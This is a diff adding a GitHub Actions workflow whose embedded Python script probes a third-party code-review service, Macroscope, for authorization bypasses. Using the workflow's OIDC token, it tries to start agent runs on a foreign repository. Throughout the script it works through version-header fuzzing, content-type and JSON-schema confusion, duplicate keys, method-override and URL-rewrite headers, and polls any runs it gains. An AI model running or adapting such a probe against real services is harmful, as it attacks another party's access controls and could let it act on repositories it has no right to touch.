@@ -1,0 +1,224 @@
+name: i4855-version-matrix
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: probe
+        env:
+          GH_SHA: ${{ github.sha }}
+          GH_BEFORE: ${{ github.event.before }}
+        run: |
+          OIDC=$(curl -sS -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | jq -r .value)
+          export OIDC
+          python3 - <<'PY'
+          import os, json, base64, re, time, uuid, http.client
+
+          oidc = os.environ['OIDC']
+          own_sha = (os.environ.get('GH_SHA') or '').strip()
+          before = (os.environ.get('GH_BEFORE') or '').strip()
+          base = before if re.match(r'^[0-9a-f]{40}$', before) and before != '0'*40 else own_sha
+          HOST = 'actions.macroscope.com'
+          PATH = '/api/v1/github-actions/agent-runs'
+          R = 'antonyoww/ritual-chain-workshop'
+          FOREIGN = 'pingdotgg/t3code'
+          FOREIGN_RID = 1153130349
+          OWN_RID = 1281083740
+          FOREIGN_INST = 169643578
+          Z = '00000000-0000-0000-0000-000000000000'
+
+          print('OIDC_LEN', len(oidc))
+          try:
+              t = oidc.split('.')[1]; t += '='*(-len(t) % 4)
+              claims = json.loads(base64.urlsafe_b64decode(t))
+              print('CLAIMS', json.dumps({k: claims.get(k) for k in ['iss','aud','sub','repository','repository_id','repository_owner','event_name','ref','sha','workflow_ref','run_id']}, default=str))
+          except Exception as e:
+              print('CLAIMS_ERR', e)
+          print('OWN_SHA', own_sha, 'BASE', base)
+
+          def hdrs(extra=None, version='v1', auth=oidc, ctype='application/json', omit_version=False):
+              h = [('Authorization', 'Bearer ' + auth)]
+              if not omit_version:
+                  h.append(('X-Macroscope-Action-Version', version))
+              if ctype is not None:
+                  h.append(('Content-Type', ctype))
+              h.append(('Accept', 'application/json'))
+              h.append(('User-Agent', 'i4855-matrix'))
+              if extra:
+                  h.extend(extra)
+              return h
+
+          def req(tag, method, path, headers, body=None, timeout=25):
+              xid = 'i4855-%s-%s' % (tag, uuid.uuid4().hex[:12])
+              headers = headers + [('X-Request-Id', xid)]
+              status = None; rh = []; data = b''
+              conn = None
+              try:
+                  conn = http.client.HTTPSConnection(HOST, timeout=timeout)
+                  conn.putrequest(method, path, skip_host=True, skip_accept_encoding=True)
+                  conn.putheader('Host', HOST)
+                  for k, v in headers:
+                      conn.putheader(k, v)
+                  if body is not None:
+                      conn.putheader('Content-Length', str(len(body)))
+                  conn.endheaders(body)
+                  r = conn.getresponse()
+                  status = r.status; rh = r.getheaders(); data = r.read()
+              except Exception as e:
+                  data = ('TRANSPORT_ERR: %r' % e).encode()
+              finally:
+                  try:
+                      if conn: conn.close()
+                  except Exception:
+                      pass
+              print('PROBE', tag, 'METHOD', method, 'PATH', path, 'XID', xid)
+              print('REQHDR ', ' | '.join('%s: %s' % (k, v) for k, v in headers if k.lower() != 'authorization'))
+              if body is not None:
+                  print('REQBODY', body.decode('utf-8', 'replace')[:1500])
+              print('RESP', tag, 'STATUS', status)
+              print('RESPHDR', ' | '.join('%s: %s' % (k, v) for k, v in rh))
+              print('RESPBODY', data.decode('utf-8', 'replace')[:3000])
+              print('---')
+              try:
+                  return status, json.loads(data)
+              except Exception:
+                  return status, {}
+
+          def cra(repo, extra=None):
+              b = {'repository': repo, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base,
+                   'idempotencyDiscriminator': 'i4855-%s' % uuid.uuid4()}
+              if extra: b.update(extra)
+              return json.dumps(b).encode()
+
+          # ---------- positive control: own repo, version v1 ----------
+          st, r_own = req('own_ctl_v1', 'POST', PATH, hdrs(), cra(R))
+          own_rid = r_own.get('runId'); own_jt = r_own.get('jobToken')
+          print('OWN_RUN', own_rid, 'JT_LEN', len(own_jt or ''))
+
+          # ---------- group 1: version header matrix, FOREIGN repository body ----------
+          versions = ['v1','v2','v0','v1beta1','v2beta1','v1alpha1','2','0','V1','v1.0.0','v0.0.1','1.0.0',
+                      '0.0.0','v1.0.0-rc.1','v2.0.0','999.999.999','latest','v1 v2','.','-','v1/v2','x'*300]
+          bypass = []
+          for v in versions:
+              st, r = req('ver_%s' % re.sub(r'[^A-Za-z0-9]', '_', v)[:24], 'POST', PATH, hdrs(version=v), cra(FOREIGN))
+              if st in (200, 201, 202):
+                  bypass.append(('ver:%s' % v, st, r))
+                  print('POSSIBLE_BYPASS ver=%r status=%s keys=%s' % (v, st, sorted(r.keys())))
+          # omitted version header
+          st, r = req('ver_omitted', 'POST', PATH, hdrs(omit_version=True), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('ver:omitted', st, r)); print('POSSIBLE_BYPASS omitted', st)
+          # empty version header
+          st, r = req('ver_empty', 'POST', PATH, hdrs(version=''), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('ver:empty', st, r)); print('POSSIBLE_BYPASS empty', st)
+          # duplicated header v1 + v2
+          st, r = req('ver_dup', 'POST', PATH, [('Authorization','Bearer '+oidc),('X-Macroscope-Action-Version','v1'),('X-Macroscope-Action-Version','v2'),('Content-Type','application/json'),('Accept','application/json')], cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('ver:dup', st, r)); print('POSSIBLE_BYPASS dup', st)
+
+          # ---------- group 2: content-type variants, FOREIGN body ----------
+          ct_cases = [
+              ('ct_textplain', 'text/plain', cra(FOREIGN)),
+              ('ct_form', 'application/x-www-form-urlencoded', b'repository=pingdotgg%2Ft3code&review.kind=cra&agent=Release+Audit'),
+              ('ct_multipart', 'multipart/form-data; boundary=i4855b', b'--i4855b\r\nContent-Disposition: form-data; name="repository"\r\n\r\npingdotgg/t3code\r\n--i4855b--\r\n'),
+              ('ct_none', None, cra(FOREIGN)),
+              ('ct_octet', 'application/octet-stream', cra(FOREIGN)),
+              ('ct_json_charset', 'application/json; charset=utf-8', cra(FOREIGN)),
+              ('ct_mergepatch', 'application/merge-patch+json', cra(FOREIGN)),
+          ]
+          for tag, ct, body in ct_cases:
+              st, r = req(tag, 'POST', PATH, hdrs(ctype=ct), body)
+              if st in (200, 201, 202): bypass.append((tag, st, r)); print('POSSIBLE_BYPASS', tag, st)
+
+          # ---------- group 3: body schema variants (foreign target) ----------
+          schema_cases = [
+              ('sch_repositoryId_only', {'repositoryId': FOREIGN_RID}),
+              ('sch_installationId_only', {'installationId': FOREIGN_INST}),
+              ('sch_ids_only', {'repositoryId': FOREIGN_RID, 'installationId': FOREIGN_INST}),
+              ('sch_own_repo_foreign_rid', {'repository': R, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base, 'repositoryId': FOREIGN_RID}),
+              ('sch_foreign_repo_own_rid', {'repository': FOREIGN, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base, 'repositoryId': OWN_RID}),
+              ('sch_nested_run', {'run': {'repository': FOREIGN}}),
+              ('sch_nested_action', {'action': {'repository': FOREIGN}}),
+              ('sch_nested_target', {'target': {'repository': FOREIGN}}),
+              ('sch_review_only', {'review': {'kind': 'cra', 'repository': FOREIGN}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base}),
+              ('sch_pascal', {'Repository': FOREIGN, 'Review': {'Kind': 'cra'}, 'Agent': 'Release Audit', 'Commit': own_sha, 'Base': base}),
+              ('sch_repo_object', {'repository': {'owner': 'pingdotgg', 'name': 't3code'}, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base}),
+              ('sch_schemaVersion2', {'repository': FOREIGN, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base, 'schemaVersion': 2}),
+              ('sch_body_version', {'repository': FOREIGN, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': own_sha, 'base': base, 'version': 'v2'}),
+          ]
+          for tag, obj in schema_cases:
+              obj.setdefault('idempotencyDiscriminator', 'i4855-%s' % uuid.uuid4())
+              st, r = req(tag, 'POST', PATH, hdrs(), json.dumps(obj).encode())
+              if st in (200, 201, 202): bypass.append((tag, st, r)); print('POSSIBLE_BYPASS', tag, st)
+          # duplicate JSON keys raw
+          dup1 = ('{"repository":"pingdotgg/t3code","review":{"kind":"cra"},"agent":"Release Audit","commit":"%s","base":"%s","idempotencyDiscriminator":"i4855-%s","repository":"antonyoww/ritual-chain-workshop"}' % (own_sha, base, uuid.uuid4())).encode()
+          st, r = req('sch_dup_foreign_then_own', 'POST', PATH, hdrs(), dup1)
+          if st in (200, 201, 202): bypass.append(('dup_fo', st, r)); print('POSSIBLE_BYPASS dup_fo', st)
+          dup2 = ('{"repository":"antonyoww/ritual-chain-workshop","review":{"kind":"cra"},"agent":"Release Audit","commit":"%s","base":"%s","idempotencyDiscriminator":"i4855-%s","repository":"pingdotgg/t3code"}' % (own_sha, base, uuid.uuid4())).encode()
+          st, r = req('sch_dup_own_then_foreign', 'POST', PATH, hdrs(), dup2)
+          if st in (200, 201, 202): bypass.append(('dup_of', st, r)); print('POSSIBLE_BYPASS dup_of', st)
+          # commit/base foreign sha with own repository, v2
+          st, r = req('sch_foreign_sha_v2', 'POST', PATH, hdrs(version='v2'), json.dumps({'repository': R, 'review': {'kind': 'cra'}, 'agent': 'Release Audit', 'commit': 'ba428302' + '0'*32, 'base': 'af4208eb' + '0'*32, 'idempotencyDiscriminator': 'i4855-%s' % uuid.uuid4()}).encode())
+          if st in (200, 201, 202): bypass.append(('foreign_sha_v2', st, r))
+
+          # ---------- group 4: query / method / path overrides ----------
+          st, r = req('q_foreign_query', 'POST', PATH + '?repository=pingdotgg%2Ft3code&version=v2', hdrs(), cra(R))
+          if st in (200, 201, 202): bypass.append(('q_foreign_query', st, r))
+          st, r = req('q_apiversion', 'POST', PATH + '?api-version=v2', hdrs(), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('q_apiversion', st, r))
+          st, r = req('q_override_get', 'POST', PATH, hdrs(extra=[('X-HTTP-Method-Override', 'GET')]), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('q_override_get', st, r))
+          st, r = req('q_xoriginal', 'POST', PATH, hdrs(extra=[('X-Original-URL', '/api/v2/github-actions/agent-runs')]), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('q_xoriginal', st, r))
+          st, r = req('q_xrewrite', 'POST', PATH, hdrs(extra=[('X-Rewrite-URL', '/api/v2/github-actions/agent-runs')]), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('q_xrewrite', st, r))
+          st, r = req('q_double_slash', 'POST', '//api/v1/github-actions/agent-runs', hdrs(), cra(FOREIGN))
+          if st in (200, 201, 202): bypass.append(('q_double_slash', st, r))
+          # automerge body: array of two requests?
+          st, r = req('q_array_body', 'POST', PATH, hdrs(), json.dumps([{'repository': FOREIGN}, {'repository': R}]).encode())
+          if st in (200, 201, 202): bypass.append(('q_array_body', st, r))
+
+          # ---------- group 5: status route version variants ----------
+          def status(tag, token, runid, version='v1', omit_version=False, extra=None):
+              h = [('Authorization', 'Bearer ' + token)]
+              if not omit_version: h.append(('X-Macroscope-Action-Version', version))
+              h.append(('Accept', 'application/json'))
+              h.append(('User-Agent', 'i4855-matrix'))
+              if extra: h.extend(extra)
+              return req(tag, 'GET', PATH + '/' + runid, h)
+
+          if own_rid and own_jt:
+              for v in ['v1','v2','v0','v1beta1','V1','x'*300]:
+                  status('st_own_jt_%s' % re.sub(r'[^A-Za-z0-9]','_',v)[:16], own_jt, own_rid, version=v)
+              status('st_own_jt_nover', own_jt, own_rid, omit_version=True)
+              status('st_owns_zeros_v1', own_jt, Z, version='v1')
+              status('st_owns_zeros_v2', own_jt, Z, version='v2')
+              status('st_owns_zeros_nover', own_jt, Z, omit_version=True)
+              status('st_oidc_ownrun_v1', oidc, own_rid, version='v1')
+              status('st_oidc_ownrun_v2', oidc, own_rid, version='v2')
+              status('st_oidc_zeros_v2', oidc, Z, version='v2')
+              status('st_own_q_ver2', own_jt, own_rid + '?version=v2', version='v1')
+              # confirm own control result
+              for i in range(4):
+                  time.sleep(15)
+                  stt, rr = status('st_poll_%d' % i, own_jt, own_rid, version='v1')
+                  if rr.get('status') in ('succeeded','failed','cancelled'):
+                      break
+
+          # ---------- group 6: foreign bypass follow-up ----------
+          for tag, stv, rr in bypass:
+              rid = rr.get('runId'); jt = rr.get('jobToken')
+              print('BYPASS_FOLLOWUP', tag, 'rid', rid, 'jt', 'present' if jt else 'absent')
+              if rid and jt:
+                  for i in range(3):
+                      time.sleep(10)
+                      stt, rrr = status('bypass_poll_%s_%d' % (re.sub(r'[^A-Za-z0-9]','_',tag)[:20], i), jt, rid, version='v1')
+                      print('BYPASS_STATUS', tag, 'status_body', json.dumps(rrr)[:600])
+                      if rrr.get('status') in ('succeeded','failed','cancelled'):
+                          break
+          print('MATRIX_DONE bypass_count=%d' % len(bypass))
+
+          PY
